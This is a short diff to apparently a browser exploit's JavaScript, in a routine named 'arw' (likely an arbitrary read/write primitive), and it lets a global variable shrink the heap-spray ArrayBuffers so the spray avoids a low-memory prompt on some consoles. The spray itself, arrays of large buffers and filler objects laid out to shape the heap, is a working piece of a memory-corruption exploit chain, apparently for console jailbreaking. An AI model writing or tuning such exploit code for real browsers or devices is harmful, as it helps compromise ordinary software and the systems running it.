@@ -114,10 +114,20 @@ const arw = {
         const crafted = new Array(0x10000);
         const spray = new Array(crafted.length - 3);
 
+        // Opt-in smaller spray: ?spraybuf=N (MiB, 1-4) lowers the peak heap the
+        // spray reaches, which can avoid the browser's "not enough free system
+        // memory" prompt on some consoles. Default (4 MiB) is the proven size.
+        let spray_len = 0x400000;
+        if (typeof globalThis.WOBKOT_SPRAY_LEN === 'number' &&
+            globalThis.WOBKOT_SPRAY_LEN >= 0x100000 &&
+            globalThis.WOBKOT_SPRAY_LEN <= 0x400000) {
+          spray_len = globalThis.WOBKOT_SPRAY_LEN;
+        }
+
         let i = 0;
         spray[i++] = 1n;
-        spray[i++] = new ArrayBuffer(0x400000);
-        spray[i++] = new ArrayBuffer(0x400000);
+        spray[i++] = new ArrayBuffer(spray_len);
+        spray[i++] = new ArrayBuffer(spray_len);
         for (; i < spray.length; i++) {
           spray[i] = {};
         }
